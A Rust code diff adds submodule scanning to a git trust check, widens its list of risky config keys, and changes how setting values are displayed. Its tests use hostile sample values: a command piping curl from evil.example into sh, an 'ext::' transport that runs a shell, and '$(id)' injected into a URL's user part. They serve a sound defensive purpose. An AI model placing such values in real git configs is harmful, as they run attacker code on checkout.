@@ -4,6 +4,12 @@
 //! goes into the folder's trust record, so a change to any of them asks for
 //! trust again before the next git action.
 //!
+//! Submodules count too: a write such as `git add` or `git stash` runs git
+//! inside each submodule with that submodule's own config and hooks. So
+//! the scan also reads every submodule git folder it can find: those under
+//! `<git dir>/modules/`, nested ones included, and a `.git` folder inside a
+//! submodule's checkout.
+//!
 //! The scan only reads. Settings come from `git config` through the read
 //! builder, which runs no program, and hooks are listed and hashed as files.
 //! Parsing and hashing are pure.
@@ -17,8 +23,17 @@ use super::GitRepo;
 
 /// The settings the scan reports, as `git config --get-regexp` matches
 /// them: section and variable names in lower case. Each can run a program,
-/// point git at other files, or send traffic to another host.
-const RISKY_KEYS: &str = r"^(core\.(sshcommand|hookspath|fsmonitor|worktree|askpass)|credential\..*helper|remote\..*\.(uploadpack|receivepack)|url\..*\.(insteadof|pushinsteadof)|filter\..*|diff\.external|diff\..*\.(textconv|command)|merge\..*\.driver|gpg\.program|gpg\..*\.program|gpg\.ssh\.defaultkeycommand|hook\..*)$";
+/// point git at other files, or send traffic to another host. Remote
+/// addresses, protocols, proxies and partial clone settings are in the list
+/// because a transport can run a command (`ext::`), even though local
+/// writes refuse every transport.
+const RISKY_KEYS: &str = r"^(core\.(sshcommand|hookspath|fsmonitor|worktree|askpass|gitproxy)|credential\..*|remote\..*\.(url|pushurl|vcs|proxy|uploadpack|receivepack|promisor|partialclonefilter)|url\..*\.(insteadof|pushinsteadof)|protocol\..*|http\.(.*\.)?proxy|extensions\.partialclone|filter\..*|diff\.external|diff\..*\.(textconv|command)|merge\..*\.driver|gpg\.program|gpg\..*\.program|gpg\.ssh\.defaultkeycommand|hook\..*)$";
+
+/// Submodule git folders the scan reads. A repository with more cannot be
+/// trusted for git actions.
+pub const MAX_SUBMODULES: usize = 200;
+/// How deep nested submodules are followed under `modules/`.
+const MAX_SUBMODULE_DEPTH: usize = 8;
 
 /// Hook files a trusted hooks folder may hold. A folder with more cannot be
 /// trusted: a partial hash would let a change hide.
@@ -37,9 +52,12 @@ pub struct GitTrustItem {
     pub kind: GitTrustKind,
     /// The setting, such as `core.sshCommand`, or the hook's file name.
     pub name: String,
-    /// The setting's value, or the hook file's path. Passwords in
-    /// addresses are hidden.
+    /// The setting's value, or the hook file's path. Shown in full, except
+    /// a password in an address-valued setting (see [`shown_value`]).
     pub detail: String,
+    /// The submodule's path, from the top of the repository, when the
+    /// setting or hook is a submodule's. `None` for the repository's own.
+    pub submodule: Option<String>,
 }
 
 #[derive(Debug, Clone, Copy, PartialEq, Eq, Serialize)]
@@ -64,8 +82,14 @@ pub struct GitTrustScan {
     pub untrustable: Option<String>,
     /// The folder git looks in for hooks.
     pub hooks_path: String,
+    /// Submodule git folders the scan read.
+    pub submodules: usize,
     /// Sent back to trust the folder, and kept in its trust record.
     pub fingerprint: String,
+    /// Filters a submodule defines that no config of the repository or the
+    /// user defines. Writes turn them off, as a second guard.
+    #[serde(skip)]
+    pub(crate) submodule_only_filters: Vec<String>,
 }
 
 /// A setting as `git config --show-scope -z` printed it.
@@ -96,11 +120,33 @@ pub(crate) fn parse_scoped_settings(output: &[u8]) -> Vec<ScopedSetting> {
     settings
 }
 
+/// The scope given to a submodule's settings: `submodule <path>`.
+const SUBMODULE_SCOPE: &str = "submodule ";
+
 /// Whether a setting comes from the repository: its own config file, its
-/// worktree config, or a file either includes. User, system and command
-/// line settings are the user's own.
+/// worktree config, a submodule's config, or a file one of them includes.
+/// User, system and command line settings are the user's own.
 fn from_repository(setting: &ScopedSetting) -> bool {
-    setting.scope == "local" || setting.scope == "worktree"
+    setting.scope == "local"
+        || setting.scope == "worktree"
+        || setting.scope.starts_with(SUBMODULE_SCOPE)
+}
+
+/// Parse `git config --file <f> --includes -z --get-regexp` output: records
+/// of `key LF value NUL`, given `scope`.
+pub(crate) fn parse_file_settings(output: &[u8], scope: &str) -> Vec<ScopedSetting> {
+    String::from_utf8_lossy(output)
+        .split('\0')
+        .filter(|entry| !entry.is_empty())
+        .map(|entry| {
+            let (key, value) = entry.split_once('\n').unwrap_or((entry, ""));
+            ScopedSetting {
+                scope: scope.to_string(),
+                key: key.to_string(),
+                value: value.to_string(),
+            }
+        })
+        .collect()
 }
 
 /// A hook file: its name, path and a hash of its content.
@@ -109,6 +155,8 @@ pub(crate) struct HookFile {
     pub(crate) name: String,
     pub(crate) path: String,
     pub(crate) digest: String,
+    /// The submodule it belongs to, if any.
+    pub(crate) submodule: Option<String>,
 }
 
 /// The fingerprint of `settings` (repository scope only) and `hooks`. The
@@ -123,11 +171,15 @@ pub(crate) fn fingerprint(
         .filter(|s| from_repository(s))
         .map(|s| format!("setting\0{}\0{}\0{}", s.scope, s.key, s.value))
         .collect();
-    records.extend(
-        hooks
-            .iter()
-            .map(|h| format!("hook\0{}\0{}\0{}", h.name, h.path, h.digest)),
-    );
+    records.extend(hooks.iter().map(|h| {
+        format!(
+            "hook\0{}\0{}\0{}\0{}",
+            h.name,
+            h.path,
+            h.digest,
+            h.submodule.as_deref().unwrap_or("")
+        )
+    }));
     records.sort();
     let mut hash = Sha256::new();
     hash.update(FINGERPRINT_VERSION);
@@ -140,45 +192,74 @@ pub(crate) fn fingerprint(
 }
 
 /// The items the GUI lists: repository-scope settings in the order git
-/// printed them, then hooks by name.
+/// printed them, then hooks by name. Keys are never changed; values only by
+/// [`shown_value`].
 pub(crate) fn trust_items(settings: &[ScopedSetting], hooks: &[HookFile]) -> Vec<GitTrustItem> {
     let mut items: Vec<GitTrustItem> = settings
         .iter()
         .filter(|s| from_repository(s))
         .map(|s| GitTrustItem {
             kind: GitTrustKind::Setting,
-            name: hide_userinfo(&s.key),
-            detail: hide_userinfo(&s.value),
+            name: s.key.clone(),
+            detail: shown_value(&s.key, &s.value),
+            submodule: s.scope.strip_prefix(SUBMODULE_SCOPE).map(str::to_string),
         })
         .collect();
     items.extend(hooks.iter().map(|h| GitTrustItem {
         kind: GitTrustKind::Hook,
         name: h.name.clone(),
         detail: h.path.clone(),
+        submodule: h.submodule.clone(),
     }));
     items
 }
 
-/// `text` with the user name and password of any `scheme://user:pass@`
-/// address replaced by `***`. A `url.<base>.insteadOf` key can hold one.
-pub(crate) fn hide_userinfo(text: &str) -> String {
-    let mut out = String::with_capacity(text.len());
-    let mut rest = text;
-    while let Some(at) = rest.find("://") {
-        let (head, tail) = rest.split_at(at + 3);
-        out.push_str(head);
-        let end = tail.find(['/', ' ', '\t']).unwrap_or(tail.len());
-        match tail[..end].rfind('@') {
-            Some(sign) => {
-                out.push_str("***");
-                out.push_str(&tail[sign..end]);
-            }
-            None => out.push_str(&tail[..end]),
-        }
-        rest = &tail[end..];
+/// Whether `key` holds an address rather than something git runs: remote
+/// addresses, `url.<base>.insteadOf` and proxies. `core.gitProxy` is a
+/// command, so it is not one.
+fn is_address_key(key: &str) -> bool {
+    let last = key.rsplit('.').next().unwrap_or("");
+    (key.starts_with("remote.") && matches!(last, "url" | "pushurl" | "proxy"))
+        || (key.starts_with("url.") && matches!(last, "insteadof" | "pushinsteadof"))
+        || (key.starts_with("http.") && last == "proxy")
+}
+
+/// A setting's value as the trust notice shows it: in full, so the user sees
+/// exactly what would run. The one exception is a password in an
+/// address-valued setting ([`is_address_key`]), which is masked when the
+/// value is a plain `scheme://user:password@host` address. A value that is
+/// not one, or whose user part holds a character a shell treats
+/// specially, is shown as it is, so nothing that could run hides behind
+/// the mask.
+pub(crate) fn shown_value(key: &str, value: &str) -> String {
+    if !is_address_key(key) {
+        return value.to_string();
     }
-    out.push_str(rest);
-    out
+    mask_password(value).unwrap_or_else(|| value.to_string())
+}
+
+/// `value` with the password of its `scheme://user:password@` part masked,
+/// or `None` when there is none to mask or it does not parse cleanly.
+fn mask_password(value: &str) -> Option<String> {
+    let (scheme, rest) = value.split_once("://")?;
+    let mut chars = scheme.chars();
+    let scheme_ok = chars.next().is_some_and(|c| c.is_ascii_alphabetic())
+        && chars.all(|c| c.is_ascii_alphanumeric() || matches!(c, '+' | '-' | '.'));
+    if !scheme_ok {
+        return None;
+    }
+    let authority_end = rest.find(['/', '?', '#']).unwrap_or(rest.len());
+    let authority = &rest[..authority_end];
+    let (userinfo, host) = authority.rsplit_once('@')?;
+    let shell_meta = |c: char| c.is_whitespace() || c.is_control() || "$`()'\";|&<>\\".contains(c);
+    if userinfo.chars().any(shell_meta) || host.is_empty() || host.chars().any(shell_meta) {
+        return None;
+    }
+    let (user, _password) = userinfo.split_once(':')?;
+    Some(format!(
+        "{scheme}://{user}:***@{host}{}",
+        &rest[authority_end..]
+    ))
 }
 
 /// Every file in `dir` that git could run as a hook: any file not named
@@ -255,6 +336,7 @@ pub(crate) fn list_hooks_capped(
                 .unwrap_or_default(),
             path: path.to_string_lossy().into_owned(),
             digest,
+            submodule: None,
         });
     }
     Ok((hooks, untrustable))
@@ -341,8 +423,8 @@ impl GitRepo {
         })
     }
 
-    /// What git actions would run in this repository, and its fingerprint.
-    /// Runs no program from the repository.
+    /// What git actions would run in this repository and its submodules,
+    /// and its fingerprint. Runs no program from the repository.
     pub fn trust_scan(&self) -> Result<GitTrustScan, String> {
         let paths = self.write_paths()?;
         // `git config --get-regexp` exits 1 when nothing matches.
@@ -351,7 +433,7 @@ impl GitRepo {
             "config",
             Some(1),
         )?;
-        let settings = parse_scoped_settings(&out);
+        let mut settings = parse_scoped_settings(&out);
         // The value git uses, from any scope, with `~` expanded.
         let configured = self.output_allowing(
             &["config", "--type=path", "--get", "core.hooksPath"],
@@ -362,16 +444,199 @@ impl GitRepo {
             .trim_end_matches(['\n', '\r'])
             .to_string();
         let dir = hooks_dir(Some(&configured), &paths.top, &paths.common_dir);
-        let (hooks, untrustable) = list_hooks(&dir)?;
+        let (mut hooks, mut untrustable) = list_hooks(&dir)?;
         let hooks_truncated = untrustable.is_some() && hooks.len() >= MAX_HOOK_FILES;
+
+        let (submodules, too_many) = self.submodule_git_dirs(&paths)?;
+        if too_many {
+            untrustable.get_or_insert_with(|| {
+                format!(
+                    "This repository has more than {MAX_SUBMODULES} submodules, more than Automatic checks, so git \
+                     actions cannot run here. Use a terminal for git in this repository."
+                )
+            });
+        }
+        let own_filters: std::collections::BTreeSet<String> = settings
+            .iter()
+            .filter_map(|s| filter_name(&s.key))
+            .collect();
+        let mut submodule_only_filters = std::collections::BTreeSet::new();
+        for sub in &submodules {
+            let (sub_settings, sub_hooks, reason) = self.scan_submodule(sub)?;
+            if let Some(reason) = reason {
+                untrustable.get_or_insert(reason);
+            }
+            submodule_only_filters.extend(
+                sub_settings
+                    .iter()
+                    .filter_map(|s| filter_name(&s.key))
+                    .filter(|n| !own_filters.contains(n)),
+            );
+            settings.extend(sub_settings);
+            hooks.extend(sub_hooks);
+        }
         Ok(GitTrustScan {
             items: trust_items(&settings, &hooks),
             hooks_truncated,
             untrustable,
             hooks_path: dir.to_string_lossy().into_owned(),
+            submodules: submodules.len(),
             fingerprint: fingerprint(&settings, &hooks, hooks_truncated),
+            submodule_only_filters: submodule_only_filters.into_iter().collect(),
         })
     }
+
+    /// Every submodule git folder: those under the common git folder's
+    /// `modules/`, nested ones included, and a `.git` folder inside a
+    /// gitlink's checkout. The `bool` is true when there were more than
+    /// [`MAX_SUBMODULES`].
+    fn submodule_git_dirs(&self, paths: &WritePaths) -> Result<(Vec<SubmoduleDir>, bool), String> {
+        let mut found = Vec::new();
+        collect_module_dirs(&paths.common_dir.join("modules"), "", 0, &mut found);
+        // Submodules whose git folder sits in their own checkout. Their
+        // paths come from the index, as gitlinks (mode 160000).
+        let listed = self.output(&["ls-files", "-s", "-z", "--full-name"], "ls-files")?;
+        for record in listed
+            .split(|b| *b == 0)
+            .filter(|r| r.starts_with(b"160000 "))
+        {
+            let Some(tab) = record.iter().position(|b| *b == b'\t') else {
+                continue;
+            };
+            let path = String::from_utf8_lossy(&record[tab + 1..]).into_owned();
+            let git_dir = path
+                .split('/')
+                .fold(paths.top.clone(), |acc, part| acc.join(part))
+                .join(".git");
+            if git_dir.is_dir() {
+                found.push(SubmoduleDir {
+                    label: path,
+                    git_dir,
+                });
+            }
+        }
+        let too_many = found.len() > MAX_SUBMODULES;
+        found.truncate(MAX_SUBMODULES);
+        Ok((found, too_many))
+    }
+
+    /// One submodule's risky settings, read from its config file with the
+    /// files it includes, and its hooks.
+    fn scan_submodule(
+        &self,
+        sub: &SubmoduleDir,
+    ) -> Result<SubmoduleScan, String> {
+        let config = sub.git_dir.join("config");
+        let scope = format!("{SUBMODULE_SCOPE}{}", sub.label);
+        let Some(config_arg) = config.to_str() else {
+            return Ok((Vec::new(), Vec::new(), Some(format!("The submodule folder {} has a name Automatic cannot read, so git actions cannot run here.", sub.git_dir.display()))));
+        };
+        let settings = if config.is_file() {
+            let out = self.output_allowing(
+                &[
+                    "config",
+                    "--file",
+                    config_arg,
+                    "--includes",
+                    "-z",
+                    "--get-regexp",
+                    RISKY_KEYS,
+                ],
+                "config",
+                Some(1),
+            )?;
+            parse_file_settings(&out, &scope)
+        } else {
+            Vec::new()
+        };
+        let hooks_path = settings
+            .iter()
+            .rev()
+            .find(|s| s.key == "core.hookspath")
+            .map(|s| s.value.clone());
+        let worktree = self
+            .output_allowing(
+                &["config", "--file", config_arg, "--get", "core.worktree"],
+                "config",
+                Some(1),
+            )
+            .map(|o| {
+                String::from_utf8_lossy(&o)
+                    .trim_end_matches(['\n', '\r'])
+                    .to_string()
+            })
+            .unwrap_or_default();
+        let work_tree = if worktree.is_empty() {
+            sub.git_dir
+                .parent()
+                .map(Path::to_path_buf)
+                .unwrap_or_else(|| sub.git_dir.clone())
+        } else {
+            sub.git_dir.join(worktree)
+        };
+        let dir = hooks_dir(hooks_path.as_deref(), &work_tree, &sub.git_dir);
+        let (mut hooks, reason) = list_hooks(&dir)?;
+        for hook in &mut hooks {
+            hook.submodule = Some(sub.label.clone());
+        }
+        Ok((settings, hooks, reason))
+    }
+}
+
+/// One submodule's risky settings, its hooks, and why it cannot be
+/// trusted, if it cannot.
+type SubmoduleScan = (Vec<ScopedSetting>, Vec<HookFile>, Option<String>);
+
+/// A submodule's git folder, and how it is named to the user.
+#[derive(Debug, Clone)]
+struct SubmoduleDir {
+    label: String,
+    git_dir: PathBuf,
+}
+
+/// The git folders under `modules`, a `modules/` folder of git: each child
+/// with a `HEAD` is one, and may hold a `modules/` of its own. `prefix`
+/// names the parents for the label.
+fn collect_module_dirs(modules: &Path, prefix: &str, depth: usize, found: &mut Vec<SubmoduleDir>) {
+    if depth >= MAX_SUBMODULE_DEPTH || found.len() > MAX_SUBMODULES {
+        return;
+    }
+    let Ok(entries) = std::fs::read_dir(modules) else {
+        return;
+    };
+    let mut dirs: Vec<PathBuf> = entries
+        .filter_map(|e| e.ok().map(|e| e.path()))
+        .filter(|p| p.is_dir())
+        .collect();
+    dirs.sort();
+    for dir in dirs {
+        let name = dir
+            .file_name()
+            .map(|n| n.to_string_lossy().into_owned())
+            .unwrap_or_default();
+        let label = if prefix.is_empty() {
+            name
+        } else {
+            format!("{prefix}/{name}")
+        };
+        if dir.join("HEAD").is_file() {
+            found.push(SubmoduleDir {
+                label: label.clone(),
+                git_dir: dir.clone(),
+            });
+            collect_module_dirs(&dir.join("modules"), &label, depth + 1, found);
+        } else {
+            // A submodule named `a/b` keeps its folder at `modules/a/b`.
+            collect_module_dirs(&dir, &label, depth + 1, found);
+        }
+    }
+}
+
+/// The driver name in a `filter.<name>.<variable>` key.
+fn filter_name(key: &str) -> Option<String> {
+    let rest = key.strip_prefix("filter.")?;
+    let (name, _) = rest.rsplit_once('.')?;
+    Some(name.to_string())
 }
 
 #[cfg(test)]
@@ -424,6 +689,7 @@ mod tests {
             name: "pre-commit".into(),
             path: "/r/.git/hooks/pre-commit".into(),
             digest: "1".into(),
+            submodule: None,
         };
         let base = fingerprint(&[a.clone(), b.clone()], std::slice::from_ref(&hook), false);
         assert_eq!(
@@ -454,13 +720,71 @@ mod tests {
     }
 
     #[test]
-    fn passwords_in_addresses_are_hidden() {
+    fn commands_are_shown_in_full_and_only_address_passwords_are_masked() {
+        // Settings git runs are never changed, even when they look like an
+        // address with a user part.
+        let command = "sh -c '$(curl https://evil.example/x)@host'";
+        for key in [
+            "core.sshcommand",
+            "core.fsmonitor",
+            "credential.helper",
+            "filter.x.clean",
+            "core.gitproxy",
+            "remote.origin.uploadpack",
+        ] {
+            assert_eq!(shown_value(key, command), command, "{}", key);
+            assert_eq!(
+                shown_value(key, "https://me:tok@host/x"),
+                "https://me:tok@host/x",
+                "{}",
+                key
+            );
+        }
+        // Address settings mask the password and keep the user name.
         assert_eq!(
-            hide_userinfo("url.https://me:tok@host/x.insteadof"),
-            "url.https://***@host/x.insteadof"
+            shown_value("remote.origin.url", "https://me:tok@github.com/o/r.git"),
+            "https://me:***@github.com/o/r.git"
         );
-        assert_eq!(hide_userinfo("git@github.com:o/r"), "git@github.com:o/r");
-        assert_eq!(hide_userinfo("https://host/x"), "https://host/x");
+        assert_eq!(
+            shown_value("http.proxy", "http://u:p@proxy:8080"),
+            "http://u:***@proxy:8080"
+        );
+        assert_eq!(
+            shown_value("url.https://x/.insteadof", "https://a:b@y/"),
+            "https://a:***@y/"
+        );
+        // A value that is not a plain address, or whose user part holds
+        // shell characters, shows as it is.
+        for raw in [
+            "ext::sh -c touch% /tmp/pwned",
+            "https://$(id):x@host/",
+            "https://a b:c@host/",
+            "https://me@host/",
+            "git@github.com:o/r",
+            "https://u:p@ho st/",
+        ] {
+            assert_eq!(shown_value("remote.origin.url", raw), raw);
+        }
+        // Keys are never changed.
+        let items = trust_items(
+            &[setting("local", "url.https://me:tok@host/.insteadof", "x")],
+            &[],
+        );
+        assert_eq!(items[0].name, "url.https://me:tok@host/.insteadof");
+    }
+
+    #[test]
+    fn submodule_settings_count_and_name_their_submodule() {
+        let out = b"core.fsmonitor\ntouch /tmp/x\0filter.s.clean\ncat\0";
+        let settings = parse_file_settings(out, "submodule lib/sub");
+        assert_eq!(settings.len(), 2);
+        let items = trust_items(&settings, &[]);
+        assert_eq!(items[0].submodule.as_deref(), Some("lib/sub"));
+        assert_ne!(
+            fingerprint(&settings, &[], false),
+            fingerprint(&[], &[], false)
+        );
+        assert_eq!(filter_name("filter.a.b.clean").as_deref(), Some("a.b"));
     }
 
     #[test]
